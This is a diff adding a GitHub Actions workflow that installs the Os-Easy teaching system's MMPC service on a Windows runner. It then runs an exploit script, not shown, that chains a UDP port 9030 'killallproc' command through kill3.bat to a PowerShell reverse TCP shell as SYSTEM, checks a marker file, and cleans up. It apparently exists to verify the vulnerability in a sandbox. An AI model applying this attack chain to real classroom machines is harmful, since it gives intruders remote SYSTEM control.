@@ -1,0 +1,167 @@
+name: probe9030_rce
+# 9030 killallproc → kill3.bat → PowerShell 反向 TCP 回连（SYSTEM）闭环验证。
+# 运行环境：windows-latest；对象：本仓库内置的 Os-Easy 教学系统包（自建 MMPC 服务）。
+on:
+  workflow_dispatch:
+    inputs:
+      wait_seconds:
+        description: '反向连接等待秒数'
+        required: false
+        default: '90'
+      rev_port:
+        description: '反向 TCP 监听端口'
+        required: false
+        default: '4444'
+      http_port:
+        description: 'PowerShell 脚本 HTTP 端口'
+        required: false
+        default: '8080'
+
+jobs:
+  probe9030_rce:
+    runs-on: windows-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: '3.8'
+
+      - name: Install-and-start-MMPC
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = "Continue"
+          $ws  = $env:GITHUB_WORKSPACE
+          $src = Join-Path $ws "os-easy multicast teaching system"
+          $lnk = Join-Path $ws "oe"
+          $out = Join-Path $ws "rce9030_output"
+          if (Test-Path $lnk) { Remove-Item $lnk -Force -Recurse }
+          New-Item -ItemType Junction -Path $lnk -Target $src | Out-Null
+          New-Item -ItemType Directory -Force -Path $out | Out-Null
+          netstat -ano | Out-File -Encoding utf8 (Join-Path $out "netstat_before.txt")
+
+          $exe = Join-Path $lnk "MMPC.exe"
+          if (-not (Test-Path $exe)) { Write-Host "ERROR: MISSING $exe"; exit 1 }
+          $svc = "OE_MMPC"
+          sc.exe stop $svc | Out-Null
+          sc.exe delete $svc | Out-Null
+          Start-Sleep -Seconds 1
+          New-Service -Name $svc -BinaryPathName ('"' + $exe + '"') `
+                      -DisplayName "OE MMPC" -StartupType Automatic -ErrorAction Stop | Out-Null
+          Start-Sleep -Seconds 1
+          try {
+            Start-Service -Name $svc -ErrorAction Stop
+            Write-Host "service started"
+          } catch {
+            Write-Host "Start-Service failed: $($_.Exception.Message); fallback Start-Process"
+            Start-Process -FilePath $exe -WorkingDirectory $lnk
+          }
+
+          $found = $false
+          for ($i = 0; $i -lt 30; $i++) {
+            Start-Sleep -Seconds 2
+            $eps = @()
+            try { $eps = Get-NetUDPEndpoint -ErrorAction SilentlyContinue | Where-Object { $_.LocalPort -eq 9030 } } catch {}
+            if ($eps.Count -gt 0) {
+              $found = $true
+              Write-Host "9030 listening after $($i * 2 + 2)s: $($eps | ForEach-Object { $_.LocalAddress + ':' + $_.LocalPort })"
+              break
+            }
+          }
+          if (-not $found) { Write-Host "WARN: 9030 not seen yet" }
+          netstat -ano | Out-File -Encoding utf8 (Join-Path $out "netstat_after_start.txt")
+          tasklist /FO CSV /NH | Out-File -Encoding utf8 (Join-Path $out "tasklist_after_start.csv")
+          exit 0
+
+      - name: Run-RCE-demo
+        shell: pwsh
+        env:
+          WAIT_SECONDS: ${{ inputs.wait_seconds }}
+          REV_PORT: ${{ inputs.rev_port }}
+          HTTP_PORT: ${{ inputs.http_port }}
+        run: |
+          $ErrorActionPreference = "Continue"
+          $ws  = $env:GITHUB_WORKSPACE
+          $out = Join-Path $ws "rce9030_output"
+          $lnk = Join-Path $ws "oe"
+          $env:PYTHONUNBUFFERED = "1"
+          $env:PYTHONIOENCODING = "utf-8"
+          python -u tools/mmpc9030_rce_demo.py `
+            --oe-dir "$lnk" --out "$out" `
+            --wait $env:WAIT_SECONDS --rev-port $env:REV_PORT --http-port $env:HTTP_PORT `
+            2>&1 | Tee-Object -FilePath (Join-Path $out "demo.log")
+          $code = $LASTEXITCODE
+          "EXITCODE=$code" | Out-File -Encoding utf8 (Join-Path $out "demo_exit.txt")
+
+          Write-Host "== after demo =="
+          netstat -ano | Out-File -Encoding utf8 (Join-Path $out "netstat_after_demo.txt")
+          if (Test-Path (Join-Path $lnk "kill3.bat")) {
+            Copy-Item (Join-Path $lnk "kill3.bat") (Join-Path $out "kill3.bat.snapshot") -Force
+            Write-Host "kill3.bat:"
+            Get-Content (Join-Path $lnk "kill3.bat") -Raw | Write-Host
+          } else {
+            "kill3.bat MISSING" | Out-File -Encoding utf8 (Join-Path $out "kill3_bat_missing.txt")
+          }
+          if (Test-Path "C:\oe_rce_marker.txt") {
+            Copy-Item "C:\oe_rce_marker.txt" (Join-Path $out "marker.txt") -Force
+            Get-Content "C:\oe_rce_marker.txt" -Raw | Write-Host
+          } else {
+            "marker MISSING" | Out-File -Encoding utf8 (Join-Path $out "marker_missing.txt")
+          }
+          exit 0
+
+      - name: Summarize
+        if: always()
+        shell: pwsh
+        run: |
+          $ws  = $env:GITHUB_WORKSPACE
+          $out = Join-Path $ws "rce9030_output"
+          $summary = Join-Path $out "summary.md"
+          "# probe9030_rce summary" | Out-File -Encoding utf8 $summary
+          "" | Out-File -Encoding utf8 -Append $summary
+          "## verdict" | Out-File -Encoding utf8 -Append $summary
+          if (Test-Path (Join-Path $out "results.json")) {
+            Get-Content (Join-Path $out "results.json") -Raw | Out-File -Encoding utf8 -Append $summary
+          } else {
+            "results.json MISSING" | Out-File -Encoding utf8 -Append $summary
+          }
+          "" | Out-File -Encoding utf8 -Append $summary
+          "## kill3.bat / marker" | Out-File -Encoding utf8 -Append $summary
+          foreach ($f in @("kill3.bat.snapshot", "marker.txt", "demo_exit.txt")) {
+            $p = Join-Path $out $f
+            "### $f" | Out-File -Encoding utf8 -Append $summary
+            if (Test-Path $p) { Get-Content $p -Raw | Out-File -Encoding utf8 -Append $summary } else { "(missing)" | Out-File -Encoding utf8 -Append $summary }
+          }
+          if (Test-Path $summary) {
+            $body = Get-Content $summary -Raw
+            $body | Out-File -Encoding utf8 -Append $env:GITHUB_STEP_SUMMARY
+          }
+          exit 0
+
+      - name: Snapshot-and-cleanup
+        if: always()
+        shell: pwsh
+        run: |
+          $ws  = $env:GITHUB_WORKSPACE
+          $out = Join-Path $ws "rce9030_output"
+          $lnk = Join-Path $ws "oe"
+          try {
+            netstat -ano | Out-File -Encoding utf8 (Join-Path $out "netstat_final.txt")
+            tasklist /FO CSV /NH | Out-File -Encoding utf8 (Join-Path $out "tasklist_final.csv")
+          } catch {}
+          sc.exe stop OE_MMPC | Out-Null
+          sc.exe delete OE_MMPC | Out-Null
+          Remove-Item (Join-Path $lnk "kill3.bat") -Force -ErrorAction SilentlyContinue
+          Remove-Item (Join-Path $lnk "kill1.bat") -Force -ErrorAction SilentlyContinue
+          Remove-Item "C:\oe_rce_marker.txt" -Force -ErrorAction SilentlyContinue
+          Get-Process | Where-Object { $_.Name -match 'MMPC|Student|LissHelper|DeviceControl' } | Stop-Process -Force -ErrorAction SilentlyContinue
+          exit 0
+
+      - name: Upload-output
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: rce9030_output
+          path: ${{ github.workspace }}/rce9030_output/
+          if-no-files-found: warn
